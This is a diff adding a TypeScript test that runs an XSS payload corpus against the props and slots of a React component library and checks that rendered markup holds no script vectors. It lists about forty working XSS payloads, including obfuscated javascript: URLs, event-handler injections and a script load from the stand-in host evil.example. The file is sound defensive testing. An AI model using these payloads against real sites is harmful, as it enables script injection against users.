@@ -1,0 +1,229 @@
+/**
+ * XSS corpus against every prop of every primitive (threat T-05; BUILD_PLAN definition of done
+ * item 6, and the first run of acceptance A1.5).
+ *
+ * For every payload in every prop (and in every slot), either the prop schema refuses it, or the
+ * rendered HTML contains no script vector: no element or attribute a primitive does not emit, no
+ * event handler, and no script URL, after decoding entities. This is a static check of server
+ * markup; the browser run that counts script executions comes with the renderer's end-to-end
+ * tests (M1-11).
+ * Run: tsx --tsconfig tsconfig.test.json test/xss.test.tsx
+ */
+import assert from "node:assert/strict";
+import { createElement, type ReactElement } from "react";
+import { renderToStaticMarkup } from "react-dom/server";
+import type { ComponentDef } from "@enid/core";
+import { PRIMITIVES } from "../src/index";
+
+let passed = 0;
+const test = (name: string, fn: () => void) => {
+  fn();
+  passed++;
+  console.log(`ok  ${name}`);
+};
+const ch = (code: number) => String.fromCharCode(code);
+
+/* ---------------- the corpus ---------------- */
+
+const STRINGS: string[] = [
+  "<script>alert(1)</script>",
+  "<SCRIPT SRC=//evil.example/x.js></SCRIPT>",
+  "<img src=x onerror=alert(1)>",
+  '"><img src=x onerror=alert(1)>',
+  "'><svg onload=alert(1)>",
+  "<svg><script>alert(1)</script></svg>",
+  "<iframe src=javascript:alert(1)></iframe>",
+  "<a href=javascript:alert(1)>x</a>",
+  "<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>",
+  "<style>@import 'javascript:alert(1)';</style>",
+  "<body onload=alert(1)>",
+  "</p><script>alert(1)</script><p>",
+  '" onmouseover="alert(1)',
+  "' onfocus='alert(1)' autofocus='",
+  "javascript:alert(1)",
+  "JaVaScRiPt:alert(1)",
+  " javascript:alert(1)",
+  "java" + ch(9) + "script:alert(1)",
+  "java" + ch(10) + "script:alert(1)",
+  "java" + ch(13) + "script:alert(1)",
+  ch(0) + "javascript:alert(1)",
+  ch(0xfeff) + "javascript:alert(1)",
+  ch(0x2028) + "javascript:alert(1)",
+  "&#106;avascript:alert(1)",
+  "&#x6A;avascript:alert(1)",
+  "javascript&colon;alert(1)",
+  "%6Aavascript:alert(1)",
+  "data:text/html,<script>alert(1)</script>",
+  "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+  "data:image/svg+xml,<svg onload=alert(1)>",
+  "vbscript:msgbox(1)",
+  "//evil.example",
+  "/" + ch(92) + "evil.example",
+  ch(92) + ch(92) + "evil.example",
+  "https://evil.example/" + '"onmouseover="alert(1)',
+  "https://user@evil.example",
+  'mailto:a@b.c" onclick="alert(1)',
+  "tel:+1<script>alert(1)</script>",
+  "{{constructor.constructor('alert(1)')()}}",
+  "${alert(1)}",
+  "<!--<img src=x onerror=alert(1)>-->",
+  "<![CDATA[<script>alert(1)</script>]]>",
+  "x".repeat(20_000),
+];
+const OTHER: unknown[] = [
+  { __html: "<script>alert(1)</script>" },
+  ["<script>alert(1)</script>"],
+  { toString: "javascript:alert(1)" },
+  null,
+  true,
+  -1,
+  1e9,
+  Number.NaN,
+];
+
+/* ---------------- the markup checker ---------------- */
+
+/** Exactly the elements and attributes the primitives emit. Anything else is a vector. */
+const ELEMENTS = new Set([
+  "div",
+  "section",
+  "article",
+  "header",
+  "footer",
+  "main",
+  "aside",
+  "nav",
+  "p",
+  "span",
+  "h1",
+  "h2",
+  "h3",
+  "h4",
+  "h5",
+  "h6",
+  "strong",
+  "em",
+  "small",
+  "img",
+  "a",
+  "button",
+]);
+const ATTRIBUTES = new Set(["class", "href", "src", "alt", "width", "height", "loading", "decoding", "target", "rel", "type"]);
+const URL_ATTRIBUTES = new Set(["href", "src"]);
+
+function decodeEntities(s: string): string {
+  return s
+    .replace(/&#x([0-9a-f]+);?/gi, (_, h: string) => String.fromCodePoint(Number.parseInt(h, 16)))
+    .replace(/&#([0-9]+);?/g, (_, d: string) => String.fromCodePoint(Number.parseInt(d, 10)))
+    .replace(/&quot;/g, '"')
+    .replace(/&apos;|&#x27;/g, "'")
+    .replace(/&lt;/g, "<")
+    .replace(/&gt;/g, ">")
+    .replace(/&colon;/gi, ":")
+    .replace(/&amp;/g, "&");
+}
+
+/** Every script vector in a piece of markup. */
+function vectors(html: string): string[] {
+  const found: string[] = [];
+  for (const tag of html.matchAll(/<\/?\s*([a-zA-Z][a-zA-Z0-9-]*)([^>]*)>/g)) {
+    const name = (tag[1] ?? "").toLowerCase();
+    if (!ELEMENTS.has(name)) found.push(`element <${name}>`);
+    for (const attr of (tag[2] ?? "").matchAll(/([^\s"'=/]+)(?:\s*=\s*"([^"]*)")?/g)) {
+      const a = (attr[1] ?? "").toLowerCase();
+      if (/^on/.test(a)) found.push(`event handler ${a}`);
+      else if (!ATTRIBUTES.has(a)) found.push(`attribute ${a}`);
+      if (URL_ATTRIBUTES.has(a)) {
+        // Decode, then drop what browsers ignore in a scheme, before reading it.
+        const url = decodeEntities(attr[2] ?? "")
+          // eslint-disable-next-line no-control-regex -- browsers drop control characters in a URL scheme; strip them the same way before checking
+          .replace(/[\u0000-\u0020\u007f-\u00a0\u2028\u2029\ufeff]/g, "")
+          .toLowerCase();
+        if (/^(javascript|data|vbscript):/.test(url)) found.push(`script URL in ${a}`);
+        if (/^(\/\/|\/\\|\\\\)/.test(url)) found.push(`other-site URL in ${a}`);
+      }
+    }
+  }
+  if (/<!--|<!\[cdata\[/i.test(html)) found.push("comment or CDATA");
+  return found;
+}
+
+test("the checker catches the vectors it is meant to catch", () => {
+  const caught = (html: string) => assert.ok(vectors(html).length > 0, `missed: ${html}`);
+  caught("<p>x</p><script>alert(1)</script>");
+  caught('<img src="x" onerror="alert(1)"/>');
+  caught('<a href="javascript:alert(1)">x</a>');
+  caught('<a href="&#106;avascript:alert(1)">x</a>');
+  caught('<a href=" java&#x09;script:alert(1)">x</a>');
+  caught('<a href="data:text/html,x">x</a>');
+  caught('<a href="//evil.example">x</a>');
+  caught('<div style="x"></div>');
+  caught("<svg></svg>");
+  assert.deepEqual(vectors('<a href="/pricing" class="enid-link">&lt;script&gt;</a>'), []);
+});
+
+/* ---------------- the run ---------------- */
+
+// eslint-disable-next-line @typescript-eslint/no-explicit-any -- each primitive has its own props
+type AnyDef = ComponentDef<any> & {
+  props: { shape: Record<string, unknown>; strict(): { safeParse(v: unknown): { success: boolean; data?: unknown } } };
+};
+
+/** A valid set of props for each primitive, so each payload is tested in one prop at a time. */
+const BASELINE: Record<string, Record<string, unknown>> = {
+  box: {},
+  stack: {},
+  text: { text: "ok" },
+  image: { src: "/a.jpg", alt: "ok" },
+  link: { href: "/ok", text: "ok" },
+  button: { label: "ok", href: "/ok" },
+};
+
+test("every payload in every prop of every primitive is refused or rendered without a script vector", () => {
+  let refused = 0;
+  let rendered = 0;
+  const failures: string[] = [];
+  for (const def of PRIMITIVES as AnyDef[]) {
+    const props = Object.keys(def.props.shape);
+    assert.ok(props.length > 0 || def.id === "box", `${def.id} has props to test`);
+    for (const prop of props) {
+      for (const payload of [...STRINGS, ...OTHER]) {
+        const input = { ...BASELINE[def.id], [prop]: payload };
+        const parsed = def.props.strict().safeParse(input);
+        if (!parsed.success) {
+          refused++;
+          continue;
+        }
+        rendered++;
+        const html = renderToStaticMarkup(def.render(parsed.data, {}) as ReactElement);
+        const found = vectors(html);
+        if (found.length) failures.push(`${def.id}.${prop} = ${JSON.stringify(payload).slice(0, 60)} -> ${found.join(", ")}`);
+      }
+    }
+  }
+  assert.deepEqual(failures, []);
+  assert.ok(refused > 0 && rendered > 0, `both paths exercised: ${refused} refused, ${rendered} rendered`);
+  console.log(`    ${refused} refused by the prop schema, ${rendered} rendered and checked`);
+});
+
+test("hostile text in a slot stays text", () => {
+  for (const def of (PRIMITIVES as AnyDef[]).filter((d) => d.slots?.includes("children"))) {
+    const parsed = def.props.strict().safeParse(BASELINE[def.id]);
+    assert.ok(parsed.success);
+    for (const payload of STRINGS) {
+      const html = renderToStaticMarkup(def.render(parsed.data, { children: createElement("span", null, payload) }) as ReactElement);
+      assert.deepEqual(vectors(html), [], `${def.id} children: ${payload.slice(0, 40)}`);
+    }
+  }
+});
+
+test("URL props accept no payload that reads as script or another site", () => {
+  for (const def of PRIMITIVES as AnyDef[]) {
+    for (const prop of ["href", "src"].filter((p) => p in def.props.shape)) {
+      const accepted = STRINGS.filter((s) => def.props.strict().safeParse({ ...BASELINE[def.id], [prop]: s }).success);
+      assert.deepEqual(accepted, [], `${def.id}.${prop} accepted a corpus payload`);
+    }
+  }
+});
+
+console.log(`\n${passed} tests passed`);
